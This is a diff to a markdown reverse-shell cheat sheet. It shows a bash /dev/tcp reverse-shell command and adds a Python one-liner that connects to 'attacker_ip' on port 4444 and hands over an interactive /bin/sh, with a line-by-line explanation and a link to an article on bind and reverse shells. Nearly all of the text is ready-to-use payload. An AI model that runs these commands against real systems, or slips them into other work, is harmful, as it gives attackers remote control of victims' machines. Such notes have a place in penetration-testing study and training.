@@ -62,6 +62,16 @@ Below command on vulnerable machine:
 `bash -i >& /dev/tcp/attacker_ip/4444 0>&1`
 
 
+### Python one-liner for a reverse shell:
+
+`python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("attacker_ip",4444));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call(["/bin/sh","-i"])'`
+
+* import socket,subprocess,os: Imports the necessary modules.
+* s=socket.socket(socket.AF_INET,socket.SOCK_STREAM): Creates a socket.
+* s.connect(("attacker_ip",4444)): Connects to the attacker's machine (replace "attacker_ip" with the attacker's IP address).
+* os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2): Redirects standard input, output, and error to the socket.
+* subprocess.call(["/bin/sh","-i"]): Launches a shell.
+
 https://www.darkrelay.com/post/bind-and-reverse-shells
 
 
